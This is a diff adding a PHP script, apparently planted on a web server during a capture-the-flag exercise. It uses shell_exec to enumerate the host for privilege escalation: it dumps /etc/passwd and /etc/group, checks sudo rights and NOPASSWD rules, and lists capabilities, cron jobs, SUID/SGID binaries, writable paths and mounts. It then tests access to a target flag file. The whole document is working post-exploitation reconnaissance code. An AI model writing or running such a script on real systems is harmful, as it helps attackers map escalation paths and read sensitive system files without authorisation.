@@ -1,0 +1,78 @@
+
+<?php
+error_reporting(0);
+
+$target = "/flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt";
+$dir = dirname($target);
+
+function section($name) {
+    echo "\n\n========== $name ==========\n";
+}
+
+function run($cmd) {
+    $out = shell_exec($cmd . " 2>&1");
+    echo ($out !== null && $out !== "") ? $out : "(sin resultados)\n";
+}
+
+section("1. IDENTIDAD");
+run("id");
+run("whoami");
+run("groups");
+run("umask");
+
+section("2. PERMISOS DE LA FLAG");
+run("namei -l " . escapeshellarg($target));
+run("stat " . escapeshellarg($target));
+run("getfacl -p " . escapeshellarg($target));
+run("ls -lad " . escapeshellarg($dir));
+
+section("3. USUARIOS Y GRUPOS");
+run("cat /etc/passwd");
+run("cat /etc/group");
+run("getent passwd 1000");
+run("getent group shadow");
+
+section("4. SUDO");
+run("sudo -n -l");
+run("grep -RniE 'www-data|NOPASSWD' /etc/sudoers /etc/sudoers.d 2>/dev/null");
+
+section("5. CAPACIDADES");
+run("grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd|NoNewPrivs):' /proc/self/status");
+run("grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd|NoNewPrivs):' /proc/1/status");
+run("command -v getcap");
+
+section("6. PROCESOS");
+run("ps -eo user,uid,pid,ppid,comm,args --sort=uid");
+
+section("7. TAREAS PROGRAMADAS");
+run("ls -la /etc/cron*");
+run("cat /etc/crontab 2>/dev/null");
+run("ls -la /var/spool/cron /var/spool/cron/crontabs 2>/dev/null");
+
+section("8. ARCHIVOS SUID Y SGID");
+run("find / -xdev -type f -perm /6000 -ls 2>/dev/null");
+
+section("9. ARCHIVOS Y DIRECTORIOS ESCRIBIBLES");
+run("find /opt /var/www /tmp /usr/local/bin -writable -ls 2>/dev/null");
+
+section("10. CONFIGURACION DE AUTENTICACION");
+run("ls -l /etc/passwd /etc/shadow /etc/group /etc/gshadow");
+run("ls -la /etc/sudoers.d");
+
+section("11. MONTAJES");
+run("grep -E '/flag|/var/www' /proc/self/mountinfo");
+run("cat /proc/self/mounts");
+
+section("12. ARCHIVOS DE LA APLICACION");
+run("find /var/www/html /opt/src -maxdepth 3 -type f -ls 2>/dev/null");
+
+section("13. INFORMACION DEL OBJETIVO");
+echo "Objetivo: $target\n";
+echo "Existe: " . (file_exists($target) ? "SI" : "NO") . "\n";
+echo "Legible por PHP: " . (is_readable($target) ? "SI" : "NO") . "\n";
+echo "Escribible por PHP: " . (is_writable($target) ? "SI" : "NO") . "\n";
+echo "Realpath: " . (realpath($target) ?: "NO DISPONIBLE") . "\n";
+echo "Tamaño: " . (filesize($target) ?: "NO DISPONIBLE") . "\n";
+
+section("FIN DEL DIAGNOSTICO");
+?>
